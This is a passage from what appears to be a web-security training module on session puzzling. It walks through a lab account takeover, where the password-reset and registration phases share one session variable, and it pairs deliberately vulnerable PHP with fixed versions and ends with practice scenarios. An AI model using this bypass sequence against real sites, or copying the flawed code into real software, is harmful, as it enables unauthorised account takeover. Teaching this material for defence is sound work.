+	<span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">login</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>])) {
+	    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+	    <span class="hljs-keyword">exit</span>;
+
+	} <span class="hljs-keyword">else</span> {
+	    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: login.php?failed=1"</span>);
+        <span class="hljs-keyword">exit</span>;
+    }
+}
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'failed'</span>])) {
+	<span class="hljs-variable">$_SESSION</span> = [];
+	<span class="hljs-title function_ invoke__">session_destroy</span>();
+    <span class="hljs-title function_ invoke__">session_start</span>();
+}
+
+&lt;SNIP&gt;
+</code></pre></div></div></section>
+<section class="lesson" id="section-17" data-section="17"><div class="lesson-kicker">Bagian 17</div><h1>Common Session Variables (Account Takeover)<a class="anchor" href="#section-17" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In our final example of session puzzling, we will encounter a more complex application that more closely illustrates how such a vulnerability may occur in real life. In this case, we cannot simply bypass authentication due to improper handling of the session variable used for authenticating the user. Instead, the session variables are used to store information for two different processes offered by the website, and these processes can be combined, leading to account takeover. In real-world engagements, session puzzling vulnerabilities often hide behind a complex series of intertwined processes, and we often need to identify them by trial and error if we don't have access to the web application's source code.</p>
+<hr>
+<h2 id="section-17-h2-1" class="anchored">Identification</h2>
+<p>As in the previous sections, we will begin by analyzing the web application for the use of session variables to identify potential points of session puzzling. The web application contains processes for user registration and password reset. While doing the user registration process, we can see that it consists of three phases:</p>
+<p><img class="md-image" src="../../assets/media/39/39beca7f360eb546.webp" alt="User Registration Phase 3 page asking to confirm information: Username &quot;testuser&quot;, Password, Description &quot;testdescription&quot;, Security Question &quot;What is 1+1?&quot;, Answer &quot;2&quot;, Phone Number &quot;1234567890&quot;, Address &quot;12345 Testcity&quot;. Includes &quot;Register&quot; button." width="1129" height="417" loading="lazy" decoding="async" data-full="../../assets/media/39/39beca7f360eb546.webp" data-caption="User Registration Phase 3 page asking to confirm information: Username &quot;testuser&quot;, Password, Description &quot;testdescription&quot;, Security Question &quot;What is 1+1?&quot;, Answer &quot;2&quot;, Phone Number &quot;1234567890&quot;, Address &quot;12345 Testcity&quot;. Includes &quot;Register&quot; button."></p>
+<p>Each phase has its own URL at <code>/register_1.php</code>, <code>/register_2.php</code>, and <code>/register_3.php</code>. Attempting to skip ahead and accessing <code>/register_3.php</code> directly results in an error message:</p>
+<p><img class="md-image" src="../../assets/media/9d/9d01b9f74d5c749d.webp" alt="Sign-in page with fields for username and password, &quot;Remember me&quot; checkbox, and &quot;Sign in&quot; button. Links for &quot;Register new User&quot; and &quot;Forgot Password?&quot;. Warning message: &quot;Please complete Phase 2 first&quot;." width="1220" height="384" loading="lazy" decoding="async" data-full="../../assets/media/9d/9d01b9f74d5c749d.webp" data-caption="Sign-in page with fields for username and password, &quot;Remember me&quot; checkbox, and &quot;Sign in&quot; button. Links for &quot;Register new User&quot; and &quot;Forgot Password?&quot;. Warning message: &quot;Please complete Phase 2 first&quot;."></p>
+<p>When we complete the password reset process, we notice that it also consists of three phases with a similar URL structure. In the third and final phase, we can set a new password for the user:</p>
+<p><img class="md-image" src="../../assets/media/47/471fd107669f0312.webp" alt="Password Reset Phase 3 page with input field for new password and &quot;Submit&quot; button." width="1281" height="342" loading="lazy" decoding="async" data-full="../../assets/media/47/471fd107669f0312.webp" data-caption="Password Reset Phase 3 page with input field for new password and &quot;Submit&quot; button."></p>
+<p>If the current phase is stored in session variables, it may be possible to confuse the web application by performing user registration and password reset concurrently. Just as in the previous sections, we can confirm that the phase is indeed stored in session variables by examining the network traffic. Let's start by completing the first phase of the password reset process for the provided user. Take note of the session cookie:</p>
+<p><img class="md-image" src="../../assets/media/b9/b9e61fddeb6ea122.webp" alt="HTTP POST request to /reset_1.php on csv_accounttakeover.htb. Includes username htb-stdnt. Response is 302 Found, sets session cookie, and redirects to reset_2.php." width="1600" height="276" loading="lazy" decoding="async" data-full="../../assets/media/b9/b9e61fddeb6ea122.webp" data-caption="HTTP POST request to /reset_1.php on csv_accounttakeover.htb. Includes username htb-stdnt. Response is 302 Found, sets session cookie, and redirects to reset_2.php."></p>
+<p>Afterward, we attempt to proceed to the second step of the reset phase with an invalid session cookie. The web server responds with an error message indicating that we have not completed phase 1:</p>
+<p><img class="md-image" src="../../assets/media/4c/4c0600e2d70fafed.webp" alt="HTTP POST request to /reset_2.php on csv_accounttakeover.htb. Includes answer 4 and invalid session cookie. Response is 302 Found, redirects to login.php with message &quot;Please complete Phase 1 first&quot;." width="1600" height="259" loading="lazy" decoding="async" data-full="../../assets/media/4c/4c0600e2d70fafed.webp" data-caption="HTTP POST request to /reset_2.php on csv_accounttakeover.htb. Includes answer 4 and invalid session cookie. Response is 302 Found, redirects to login.php with message &quot;Please complete Phase 1 first&quot;."></p>
+<p>Now, to confirm that our valid session contains the information that we completed the first phase, we can insert our valid session cookie from the first request:</p>
+<p><img class="md-image" src="../../assets/media/2e/2e07cd49d94f9708.webp" alt="HTTP POST request to /reset_2.php on csv_accounttakeover.htb. Includes answer 4 and session cookie. Response is 302 Found, redirects to reset_3.php." width="1600" height="257" loading="lazy" decoding="async" data-full="../../assets/media/2e/2e07cd49d94f9708.webp" data-caption="HTTP POST request to /reset_2.php on csv_accounttakeover.htb. Includes answer 4 and session cookie. Response is 302 Found, redirects to reset_3.php."></p>
+<p>We are now redirected to the third phase. This confirms that the phase is stored in the session variable that corresponds to our session.</p>
+<hr>
+<h2 id="section-17-h2-2" class="anchored">Exploitation</h2>
+<p>We know that the phase we are currently in is stored in the session variable. For an exploit, let's determine potential targets in the web application. We want to access the admin account, so the password reset functionality seems like the obvious choice. Here is an overview of the three phases:</p>
+<ul>
+<li>First phase: Provide the username</li>
+<li>Second phase: Answer the security question</li>
+<li>Third phase: Reset the password</li>
+</ul>
+<p>Since we do not know the answer to the admin account's security question, a potential exploit would be to provide the username in the first step, then skip to the third step to reset the password without ever answering the security question. Doing this directly is not possible because the phase is stored in the session variable. However, if the same session variable is reused to store the phase of the registration process, we could manipulate it to skip the security question with the following sequence of actions:</p>
+<ul>
+<li>Do the first phase of the password reset process for the <code>admin</code> account</li>
+<li>Complete phases 1 and 2 of the registration process, marking them complete in our session</li>
+<li>Access <code>/reset_3.php</code> to set the password of the admin account</li>
+</ul>
+<p>Doing so successfully resets the admin password:</p>
+<p><img class="md-image" src="../../assets/media/99/99ef6feb90191f99.webp" alt="HTTP POST request to /reset_3.php on csv_accounttakeover.htb. Includes password newadminpw and session cookie. Response is 302 Found, redirects to login.php." width="1600" height="256" loading="lazy" decoding="async" data-full="../../assets/media/99/99ef6feb90191f99.webp" data-caption="HTTP POST request to /reset_3.php on csv_accounttakeover.htb. Includes password newadminpw and session cookie. Response is 302 Found, redirects to login.php."></p>
+<p>This session puzzling vulnerability results from reusing the same session variable to store the phase of two different processes. If these processes are executed concurrently, it is possible to bypass the security question in the password reset process, thereby leading to account takeover.</p>
+<p>Let's examine a simplified code snippet again to illustrate how the vulnerability occurs. The registration process uses the session variable <code>Phase</code> to track the user's current phase in the registration process, preventing them from skipping ahead until previous phases are completed. Here is a simplified code snippet from <code>register_1.php</code>:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reg_username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];  
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reg_desc'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Description'</span>];  
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reg_pw'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>];  
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reg_question'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Question'</span>];  
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reg_answer'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Answer'</span>];  
+
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Phase'</span>] = <span class="hljs-number">2</span>;
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: register_2.php"</span>);
+    <span class="hljs-keyword">exit</span>;
+}
+
+&lt;SNIP&gt;
+</code></pre></div><p>The phase is then checked in the following step, <code>register_2.php</code>:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Phase'</span>] !== <span class="hljs-number">2</span>){
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: login.php?msg=Please complete Phase 1 first"</span>);
+	<span class="hljs-keyword">exit</span>;
+};
+
+&lt;SNIP&gt;
+</code></pre></div><p>The vulnerability occurs because the password reset process uses the same session variable <code>Phase</code> to keep track of the phase. Thus, it is possible to perform the two processes concurrently and skip the security question to reset the admin user's password. Here is a simplified code snippet from <code>reset_1.php</code>:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+	<span class="hljs-variable">$user_data</span> = <span class="hljs-title function_ invoke__">fetch_user_data</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>]);
+
+    <span class="hljs-keyword">if</span> (<span class="hljs-variable">$user_data</span>) {
+		<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'reset_username'</span>] = <span class="hljs-variable">$user_data</span>[<span class="hljs-string">'username'</span>];
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Phase'</span>] = <span class="hljs-number">2</span>;
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: reset_2.php"</span>);
+        <span class="hljs-keyword">exit</span>;
+	}
+	
+	&lt;SNIP&gt;
+}
+
+&lt;SNIP&gt;
+</code></pre></div></div></section>
+<section class="lesson" id="section-18" data-section="18"><div class="lesson-kicker">Bagian 18</div><h1>Session Puzzling Prevention<a class="anchor" href="#section-18" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>After examining various methods for identifying and exploiting session puzzling vulnerabilities, let's discuss how we can protect ourselves from this type of attack. Improper handling of session variables can potentially introduce session puzzling vulnerabilities. In particular, the reuse of session variables, premature session population, or insecure default values for session variables can be sources of session puzzling vulnerabilities.</p>
+<hr>
+<h2 id="section-18-h2-1" class="anchored">Insecure Configurations</h2>
+<p>Session puzzling vulnerabilities can occur in any web application that stores data in session variables. Let's examine a few of the misconfigurations that caused the session puzzling vulnerabilities in the previous sections and how to prevent them.</p>
+<h4>Insecure Defaults</h4>
+<p>Session puzzling vulnerabilities caused by insecure defaults typically occur when the session is initialized or reset to an inappropriate default value. The following is a simplified example code snippet:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-comment">// login</span>
+<span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">check_password</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) {
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'user_id'</span>] = <span class="hljs-title function_ invoke__">get_user_id</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>]);
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+    <span class="hljs-keyword">die</span>();
+} <span class="hljs-keyword">else</span> {
+	<span class="hljs-keyword">echo</span> <span class="hljs-string">"Unauthorized"</span>;
+}
+
+<span class="hljs-comment">// logout</span>
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'logout'</span>])) {
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'user_id'</span>] = <span class="hljs-number">0</span>;
+}
+</code></pre></div><p>Upon login, the web application stores the user ID in a session variable to identify the currently logged-in user. However, when the user logs out, the user ID is set to <code>0</code>. This can be an insecure default if the user ID <code>0</code> is a valid value.</p>
+<p>To prevent this vulnerability, we should not set the variable to a default value, but rather unset the session so that no <code>user_id</code> property is present. This corresponds to emptying the session variable completely. In PHP, this can be achieved with the following code:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-comment">// logout</span>
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'logout'</span>])) {
+	<span class="hljs-title function_ invoke__">session_start</span>();
+	<span class="hljs-title function_ invoke__">session_unset</span>();
+	<span class="hljs-title function_ invoke__">session_destroy</span>();
+}
+</code></pre></div><h4>Common Session Variables</h4>
+<p>Another issue we have seen in previous sections is the reuse of session variables. Look at the following code for a login function:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">login</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>])) {
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+        <span class="hljs-keyword">exit</span>;
+    } <span class="hljs-keyword">else</span> {
+        &lt;SNIP&gt;
+    }
+}
+</code></pre></div><p>This web application also implements a password reset functionality with a code similar to the following:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-variable">$user_data</span> = <span class="hljs-title function_ invoke__">fetch_user_data</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>]);
+
+    <span class="hljs-keyword">if</span> (<span class="hljs-variable">$user_data</span>) {
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Username'</span>] = <span class="hljs-variable">$user_data</span>[<span class="hljs-string">'username'</span>];
+
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: security_question.php"</span>);
+        <span class="hljs-keyword">die</span>();
+    }
+}
+</code></pre></div><p>If a valid username is entered, the web application stores it in a session variable to fetch the current user's security question in the next step. However, the session variable <code>Username</code> is reused in the login process. This means that entering the username during the password reset process populates the same session variable that is used to check whether a user is authenticated, leading to the authentication bypass vulnerabilities we have seen previously.</p>
+<p>To prevent this, it is best not to reuse session variables across different processes in a web application, as it can be challenging to track how processes interact and may be combined to bypass individual checks. Additionally, a separate session variable should be used to keep track of whether a user is currently logged in. Following is a simple, improved example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">login</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>])) {
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'auth_username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+        <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'is_logged_in'</span>] = <span class="hljs-literal">true</span>;
+
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+        <span class="hljs-keyword">exit</span>;
+    } <span class="hljs-keyword">else</span> {
+        &lt;SNIP&gt;
+    }
+}
+</code></pre></div><h4>Premature Population</h4>
+<p>Another common source of session puzzling vulnerabilities is the premature population of session variables, which can occur when placing the session variable assignment outside an intended if-statement or by simply confusing the steps of a process on the web server. Let's examine an example of a login process:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'auth_username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'is_logged_in'</span>] = <span class="hljs-literal">true</span>;
+
+    <span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">login</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>])) {
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+        <span class="hljs-keyword">exit</span>;
+
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: login.php?failed=1"</span>);
+        <span class="hljs-keyword">exit</span>;
+    }
+}
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'failed'</span>])) {
+    <span class="hljs-title function_ invoke__">session_start</span>();
+	<span class="hljs-title function_ invoke__">session_unset</span>();
+	<span class="hljs-title function_ invoke__">session_destroy</span>();
+}
+</code></pre></div><p>We can see that the session variables are populated immediately after the form has been submitted. The user is then redirected if the login is successful, and an error message is displayed if it fails. Afterward, the session is destroyed. Due to the premature population of the session variables, the user is thus considered logged in by the web server before the password is checked. This can easily be prevented by ensuring that the session variables are not populated prematurely, but only after the login process has been completed:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'login_fail_user'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+
+    <span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">login</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Password'</span>])) {
+	    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'auth_username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+	    <span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'is_logged_in'</span>] = <span class="hljs-literal">true</span>;
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+        <span class="hljs-keyword">exit</span>;
+
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: login.php?failed=1"</span>);
+        <span class="hljs-keyword">exit</span>;
+    }
+}
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'failed'</span>])) {
+    <span class="hljs-title function_ invoke__">session_start</span>();
+	<span class="hljs-title function_ invoke__">session_unset</span>();
+	<span class="hljs-title function_ invoke__">session_destroy</span>();
+}
+</code></pre></div><hr>
+<h2 id="section-18-h2-2" class="anchored">General Remarks</h2>
+<p>The above examples highlight various issues that can lead to session puzzling vulnerabilities. In complex web applications that support multiple processes using session variables, session puzzling can be challenging to identify, even with access to the source code. Therefore, generally preventing session puzzling is not easy. However, there are some general best practices that we should follow when handling session variables:</p>
+<ul>
+<li>Completely unset session variables instead of setting a default value at re-initialization</li>
+<li>Use a single session variable only for a single, dedicated purpose</li>
+<li>Only populate a session variable if all prerequisites are fulfilled and the corresponding process is complete</li>
+</ul>
+</div></section>
+<section class="lesson" id="section-19" data-section="19"><div class="lesson-kicker">Bagian 19</div><h1>HTTP Misconfigurations - Skills Assessment - Easy<a class="anchor" href="#section-19" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-19-h2-1" class="anchored">Scenario</h2>
+<p>The security firm <code>SessionNova Systems</code> has commissioned an external penetration test of its new web-based Dashboard. Although the company specializes in advanced session management technologies and prides itself on the resilience of its proprietary session-handling framework, SessionNova wants independent assurance that no hidden weaknesses or implementation oversights remain. You have been tasked with evaluating the Dashboard specifically for vulnerabilities related to session handling to determine whether flaws in the session lifecycle could expose sensitive data or compromise user accounts. Try to apply the concepts covered in this module to assess the integrity of the system and identify any weaknesses in its session-management controls.</p>
+</div></section>
+<section class="lesson" id="section-20" data-section="20"><div class="lesson-kicker">Bagian 20</div><h1>HTTP Misconfigurations - Skills Assessment - Hard<a class="anchor" href="#section-20" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-20-h2-1" class="anchored">Scenario</h2>
+<p>The digital publishing company <code>AtlasQuill Media</code> has commissioned an external penetration test of its Content Management System after deploying a new HTTP caching layer intended to boost site performance and scalability. Although the company is confident that the upgrade will streamline content delivery, it is concerned that misconfigurations or oversights could inadvertently expose sensitive data or allow unauthorized access to restricted content. You have been tasked with evaluating the platform specifically for weaknesses introduced by the new caching system. Try to apply the techniques covered in this module to assess the web application and determine whether the caching implementation undermines the system's overall security.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">20 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to HTTP Misconfigurations</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">HTTP Attacks</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Introduction to Web Cache Poisoning</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Inner Workings of Web Caches</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Web Cache Configuration</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Identifying Unkeyed Parameters</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Unkeyed GET Parameters</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Unkeyed Headers</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Web Cache Poisoning Attacks</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Exploitation &amp; Impact of Web Cache Poisoning</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Cache Busters</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Advanced Cache Poisoning Techniques</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Fat GET</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Parameter Cloaking</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Tools &amp; Prevention</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Tools of the Trade</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Web Cache Poisoning Prevention</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Introduction to Host Header Attacks</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">HTTP Host Header</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Host Header Vulnerabilities</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Override Headers</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Authentication Bypass</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Identification &amp; Exploitation</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Fuzzing</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Password Reset Poisoning</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Identification</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Exploitation</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Solving the lab</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Web Cache Poisoning</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Identification</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Exploitation</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Bypassing Flawed Validation</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Identification</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Exploitation</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Host Header Attacks Prevention</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Insecure Configurations</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Introduction to Session Puzzling</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">HTTP is a stateless protocol</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">Stateful &amp; Stateless Session Tokens</a></li><li><a href="#section-13-h2-3" data-toc-link="section-13-h2-3">Session Puzzling</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Weak Session IDs</span></a><ol class="toc-sub"><li><a href="#section-14-h2-1" data-toc-link="section-14-h2-1">Short Session IDs</a></li><li><a href="#section-14-h2-2" data-toc-link="section-14-h2-2">Insufficient Randomness in Session IDs</a></li></ol></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>Common Session Variables (Auth Bypass)</span></a><ol class="toc-sub"><li><a href="#section-15-h2-1" data-toc-link="section-15-h2-1">Identification</a></li><li><a href="#section-15-h2-2" data-toc-link="section-15-h2-2">Exploitation</a></li></ol></li><li><a href="#section-16" data-toc-link="section-16"><span class="toc-num">16</span><span>Premature Session Population (Auth Bypass)</span></a><ol class="toc-sub"><li><a href="#section-16-h2-1" data-toc-link="section-16-h2-1">Identification</a></li><li><a href="#section-16-h2-2" data-toc-link="section-16-h2-2">Exploitation</a></li></ol></li><li><a href="#section-17" data-toc-link="section-17"><span class="toc-num">17</span><span>Common Session Variables (Account Takeover)</span></a><ol class="toc-sub"><li><a href="#section-17-h2-1" data-toc-link="section-17-h2-1">Identification</a></li><li><a href="#section-17-h2-2" data-toc-link="section-17-h2-2">Exploitation</a></li></ol></li><li><a href="#section-18" data-toc-link="section-18"><span class="toc-num">18</span><span>Session Puzzling Prevention</span></a><ol class="toc-sub"><li><a href="#section-18-h2-1" data-toc-link="section-18-h2-1">Insecure Configurations</a></li><li><a href="#section-18-h2-2" data-toc-link="section-18-h2-2">General Remarks</a></li></ol></li><li><a href="#section-19" data-toc-link="section-19"><span class="toc-num">19</span><span>HTTP Misconfigurations - Skills Assessment - Easy</span></a><ol class="toc-sub"><li><a href="#section-19-h2-1" data-toc-link="section-19-h2-1">Scenario</a></li></ol></li><li><a href="#section-20" data-toc-link="section-20"><span class="toc-num">20</span><span>HTTP Misconfigurations - Skills Assessment - Hard</span></a><ol class="toc-sub"><li><a href="#section-20-h2-1" data-toc-link="section-20-h2-1">Scenario</a></li></ol></li></ol>
